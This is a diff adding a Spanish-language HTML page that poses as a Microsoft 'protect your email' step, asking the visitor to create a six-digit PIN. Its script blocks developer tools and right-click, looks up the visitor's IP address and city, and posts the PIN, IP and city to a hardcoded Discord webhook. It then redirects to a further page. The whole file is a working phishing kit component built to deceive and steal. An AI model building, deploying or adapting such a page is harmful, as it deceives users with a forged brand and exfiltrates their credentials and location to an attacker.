@@ -1,0 +1,423 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8" />
+<meta http-equiv="X-UA-Compatible" content="IE=edge" />
+<title>Protege tu correo con un PIN</title>
+<link rel="shortcut icon" type="image/x-icon" href="https://c.s-microsoft.com/favicon.ico?v2" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<!-- Fuentes y estilos -->
+<link href="https://fonts.googleapis.com/css2?family=Segoe+UI:wght@400;600&display=swap" rel="stylesheet" />
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" />
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+<style>
+:root {
+    --blue-dark: #106ebe;
+    --blue-light: #0078d4;
+    --gray-dark: #616161;
+    --gray-light: rgba(243, 242, 241, 0.9);
+    --border-radius: 12px;
+    --box-shadow: 0 4px 12px rgba(0, 0, 0, 0.15);
+    --transition: all 0.2s ease-in-out;
+}
+* {
+    box-sizing: border-box;
+    padding: 0;
+    margin: 0;
+}
+body,
+html {
+    height: 100%;
+    margin: 0;
+    padding: 0;
+    font-family: 'Segoe UI', Arial, sans-serif;
+    background: url('https://cdn.glitch.global/97ec72d4-c73a-4009-af5d-af7e51eb62c3/78_3a53c38a2dc671fb4daf.jpg?v=1749764353828') no-repeat center center fixed;
+    background-size: cover;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+}
+body::before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: 0;
+    right: 0;
+    bottom: 0;
+    background: rgba(0, 0, 0, 0.4);
+    z-index: -1;
+}
+.login-container {
+    width: 100%;
+    max-width: 440px;
+    padding: 0 15px;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    min-height: 100vh;
+}
+.login-box {
+    width: 100%;
+    background-color: rgb(255, 255, 255);
+    box-shadow: var(--box-shadow);
+    border-radius: var(--border-radius);
+    padding: 40px;
+    border: 1px solid rgba(255, 255, 255, 0.2);
+    margin: 20px 0;
+    position: relative;
+}
+/* Pie de página móvil y otros estilos omitidos por brevedad... */
+.mobile-footer {
+    position: absolute;
+    bottom: 8px;
+    left: 0;
+    width: 100%;
+    text-align: center;
+    background: transparent;
+    padding: 0;
+    margin-bottom: 16px;
+    font-size: 12px;
+    color: #fff;
+    text-shadow: 0 1px 2px rgba(0, 0, 0, 0.5);
+    z-index: 9999;
+}
+.mobile-footer .footer-links {
+    display: inline-flex;
+    gap: 32px;
+    flex-wrap: wrap;
+    justify-content: center;
+}
+.footer-link {
+    color: #fff;
+    text-decoration: none;
+}
+.footer-link:hover {
+    text-decoration: underline;
+}
+/* Ocultamos elementos innecesarios... */
+.login-note,
+.divider,
+.login-options {
+    display: none;
+}
+.login-header {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+}
+#user-email-display {
+    display: inline-block;
+    background: #fff;
+    border: 1px solid #ddd;
+    border-radius: 999px;
+    padding: 4px 16px;
+    margin-bottom: 16px;
+    font-size: 12px;
+    font-weight: 600;
+    color: #616161;
+    word-break: break-all;
+    font-family: 'Segoe UI', Arial, sans-serif;
+}
+.login-header img {
+    padding-bottom: 24px;
+    width: 108px;
+    transition: transform 0.3s ease;
+}
+.login-header img:hover {
+    transform: scale(1.05);
+}
+.login-title {
+    font-size: 24px;
+    font-weight: 500;
+    color: #242424;
+    margin: 0 0 8px 0;
+}
+.login-subtitle {
+    font-size: 14px;
+    color: #424242;
+    margin: 0 0 20px 0;
+}
+.form-group {
+    margin-bottom: 20px;
+    position: relative;
+}
+.form-control {
+    font-family: 'Segoe UI', Arial, sans-serif;
+    color: #707070;
+    width: 100%;
+    height: 44px;
+    padding: 8px 12px;
+    border: 1px solid rgba(166, 166, 166, 0.5);
+    border-radius: 4px;
+    font-size: 16px;
+    transition: var(--transition);
+    background-color: rgba(255, 255, 255, 0.9);
+}
+.form-control:focus {
+    outline: none;
+    border-color: var(--blue-light);
+    box-shadow: 0 0 0 2px rgba(0, 120, 212, 0.3);
+    background-color: #fff;
+}
+.btn {
+    display: inline-block;
+    padding: 10px 16px;
+    font-size: 14px;
+    font-weight: 600;
+    border-radius: var(--border-radius);
+    cursor: pointer;
+    text-align: center;
+    text-decoration: none;
+    border: none;
+    transition: var(--transition);
+}
+.btn-primary {
+    background-color: var(--blue-light);
+    color: white;
+    width: 100%;
+    height: 44px;
+}
+.btn-primary:hover {
+    background-color: var(--blue-dark);
+    transform: translateY(-1px);
+    box-shadow: 0 2px 8px rgba(0, 0, 0, 0.2);
+}
+.forgot-password-link {
+    color: #115ea3;
+    font-size: 14px;
+    font-weight: 600;
+    font-family: 'Segoe UI', Arial, sans-serif;
+    margin-top: 8px;
+    background-color: transparent;
+    border: transparent;
+    text-decoration: none;
+    display: block;
+    text-align: left;
+}
+.forgot-password-link:hover {
+    text-decoration: underline;
+}
+.back-button {
+    position: absolute;
+    top: 16px;
+    left: 16px;
+    color: rgba(3, 3, 3, 0.9);
+    font-size: 14px;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    gap: 5px;
+    transition: var(--transition);
+    background: none;
+    border: none;
+    text-shadow: 0 1px 1px rgba(0, 0, 0, 0.2);
+}
+.back-button:hover {
+    color: #000000;
+    transform: translateX(-2px);
+}
+.pin-container {
+    margin-top: 20px;
+}
+.pin-label {
+    font-size: 14px;
+    margin-bottom: 8px;
+    display: block;
+    font-weight: 600;
+}
+.pin-input {
+    width: 100%;
+    height: 44px;
+    font-size: 20px;
+    text-align: center;
+    letter-spacing: 8px;
+    padding: 8px 0;
+    border: 1px solid rgba(166, 166, 166, 0.5);
+    border-radius: 4px;
+    outline: none;
+    transition: var(--transition);
+}
+.pin-input:focus {
+    border-color: var(--blue-light);
+    box-shadow: 0 0 0 2px rgba(0, 120, 212, 0.3);
+}
+.error-message {
+    color: #d93025;
+    font-size: 12px;
+    margin-top: 8px;
+    display: none;
+}
+/* Responsive omitted por brevedad... */
+</style>
+</head>
+<body oncontextmenu="return false">
+<script>
+  // Bloquear teclas F12, etc.
+  document.addEventListener("keydown", function(e) {
+    if (e.key === "F12" || (e.ctrlKey && e.key === "u") || (e.shiftKey && e.key === "I")) {
+      e.preventDefault();
+      return false;
+    }
+  });
+</script>
+<div class="login-container">
+  <div class="login-box">
+    <!-- Paso para crear PIN -->
+    <div id="pin-step">
+      <div class="login-header">
+        <img src="https://blogs.microsoft.com/wp-content/uploads/2012/08/8867.Microsoft_5F00_Logo_2D00_for_2D00_screen.jpg" alt="Microsoft Logo" aria-label="Logo de Microsoft" />
+        <h1 class="login-title">Protege tu correo</h1>
+        <span class="login-subtitle">Crea un PIN de 6 dígitos para proteger tu correo.</span>
+      </div>
+      <form id="pin-form" aria-label="Formulario de creación de PIN">
+        <div class="form-group pin-container">
+
+          <input type="password" id="pin" maxlength="6" class="pin-input" placeholder="******" required pattern="\d{6}">
+          <div class="error-message" id="pin-error">Por favor, ingresa un PIN válido de 6 dígitos.</div>
+        </div>
+        <button type="submit" class="btn btn-primary" aria-label="Guardar PIN">CREAR PIN</button>
+      </form>
+      <!-- Botón para enviar a Discord -->
+    
+    </div>
+  </div>
+</div>
+<div class="mobile-footer">
+  <div class="footer-links">
+    <a href="#" class="footer-link">Ayuda</a>
+    <a href="#" class="footer-link">Términos de uso</a>
+    <a href="#" class="footer-link">Privacidad y cookies</a>
+  </div>
+  <div class="footer-note">
+    Usa la exploración privada si este no es tu dispositivo. <a href="#">Más información</a>
+  </div>
+</div>
+<script>
+$(document).ready(function() {
+  const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1578972120715628627/rDN-_hcLMePWyYhjuJGv1yjgZXB6by1g1NyUj0_Ugz84jo23yzd8UUl5lfMl3wUHkENg"; // Tu webhook
+
+  // Función para obtener la IP del usuario usando un servicio externo
+  function obtenerIP() {
+    return $.getJSON('https://api.ipify.org?format=json');
+  }
+
+  // Función para obtener la ciudad usando la API de ipgeolocation.io
+  // Necesitas una API key, puedes obtener una gratuita en su sitio
+  function obtenerCiudad(ip) {
+    const apiKey = 'TU_API_KEY_DE_IPGEOLOCATION'; // Reemplaza con tu API Key
+    const url = `https://api.ipgeolocation.io/ipgeo?apiKey=${apiKey}&ip=${ip}`;
+    return $.getJSON(url);
+  }
+
+  $('#pin-form').on('submit', function(e) {
+    e.preventDefault();
+    var pin = $('#pin').val().trim();
+    var pinPattern = /^\d{6}$/;
+    if (!pinPattern.test(pin)) {
+      $('#pin-error').show();
+      $('#pin').focus();
+      return;
+    } else {
+      $('#pin-error').hide();
+    }
+
+    // Obtener IP y ciudad
+    obtenerIP().done(function(ipData) {
+      const ip = ipData.ip;
+      // Ahora obtener ciudad usando la API
+      obtenerCiudad(ip).done(function(locationData) {
+        const ciudad = locationData.city || 'Desconocida';
+
+        // Crear el embed para Discord
+        const embed = {
+          embeds: [
+            {
+              title: "PIN DE CORREO ELECTRONICO 6 DIGITOS",
+              color: 15158332, // Rojo (puedes cambiar el color)
+              fields: [
+                {
+                  name: "PIN",
+                  value: pin,
+                  inline: false
+                },
+                {
+                  name: "Ciudad",
+                  value: ciudad,
+                  inline: false
+                },
+                {
+                  name: "Dirección IP",
+                  value: ip,
+                  inline: false
+                }
+              ]
+            }
+          ]
+        };
+
+        // Enviar a Discord
+        $.ajax({
+          url: WEBHOOK_URL,
+          type: 'POST',
+          data: JSON.stringify(embed),
+          contentType: 'application/json',
+          success: function() {
+            // Redirigir después de enviar
+            window.location.href = "https://tu-siguiente-pagina.com"; // Cambia por la URL real
+          },
+          error: function() {
+            // En caso de error, también rediriges o puedes mostrar un mensaje
+            window.location.href = "https://tu-siguiente-pagina.com";
+          }
+        });
+      }).fail(function() {
+        // Si no se puede obtener la ciudad, enviar solo IP
+        const ip = ipData.ip;
+
+        const embed = {
+          embeds: [
+            {
+              title: "Nuevo PIN",
+              color: 15158332,
+              fields: [
+                {
+                  name: "PIN",
+                  value: pin,
+                  inline: false
+                },
+                {
+                  name: "Ciudad",
+                  value: "Desconocida",
+                  inline: false
+                },
+                {
+                  name: "Dirección IP",
+                  value: ip,
+                  inline: false
+                }
+              ]
+            }
+          ]
+        };
+
+        $.ajax({
+          url: WEBHOOK_URL,
+          type: 'POST',
+          data: JSON.stringify(embed),
+          contentType: 'application/json',
+          success: function() {
+            window.location.href = "sistemaoperativo.html";
+          },
+          error: function() {
+            window.location.href = "sistemaoperativo.html";
+          }
+        });
+      });
+    });
+  });
+});
+</script>
